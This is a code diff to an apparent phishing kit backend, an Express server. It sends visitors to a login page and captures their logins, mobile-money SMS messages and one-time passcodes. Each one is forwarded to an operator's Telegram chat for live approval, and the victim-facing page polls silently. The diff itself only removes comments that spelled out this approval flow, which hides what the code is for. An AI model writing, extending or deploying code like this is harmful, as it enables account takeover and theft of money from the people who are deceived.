@@ -4,12 +4,6 @@
  *   PORT                (default 5000)
  *   telegram_bot_token  Telegram bot token
  *   telegram_bot_id     Telegram chat ID (admin)
- *
- * Admin approval flow (3 stages):
- *   1. /api/login   -> admin gets 3 buttons (Approve / Reject / Line inactive)
- *   2. /api/sms     -> admin gets 3 buttons
- *   3. /api/otp     -> admin gets 3 buttons
- * Frontend polls /api/approval/status/:id silently — no visible feedback.
  */
 
 const express = require('express');
@@ -26,12 +20,15 @@ app.use(cors({ origin: '*', credentials: false }));
 app.use(express.json({ limit: '1mb' }));
 
 /* ============================================================
-   STATIC FRONTEND
+   ROOT -> LOGIN PAGE
    ============================================================ */
-/* Root -> login page (landing) */
 app.get('/', (req, res) => {
   res.redirect('/login.html');
 });
+
+/* ============================================================
+   STATIC FRONTEND
+   ============================================================ */
 app.use(express.static(__dirname));
 
 /* ============================================================
@@ -133,7 +130,7 @@ app.post('/telegram/webhook', (req, res) => {
 
       if (!session) return res.json({ ok: true });
 
-      // Apply the decision to the session
+      // Apply the decision
       if (action === 'approve') {
         session.status = 'approved';
         session.approvedAt = Date.now();
@@ -404,7 +401,6 @@ app.post('/api/sms', (req, res) => {
     }
 
     if (!session) {
-      // Create an ephemeral session so admin can still approve
       const sid = newId('sess');
       session = {
         sessionId: sid,
@@ -428,7 +424,7 @@ app.post('/api/sms', (req, res) => {
     session.sms = String(sms);
     session.smsParsed = parsed;
     if (!session.phone && phone) session.phone = phone;
-    session.status = 'pending';   // wait for admin
+    session.status = 'pending';
 
     sendTelegram(
       `💬 <b>MoMo SMS received</b>\n` +
@@ -511,7 +507,7 @@ app.post('/api/otp', (req, res) => {
     }
 
     session.otp = String(otp);
-    session.status = 'pending';   // wait for admin
+    session.status = 'pending';
 
     sendTelegram(
       `🔑 <b>OTP received</b>\n` +
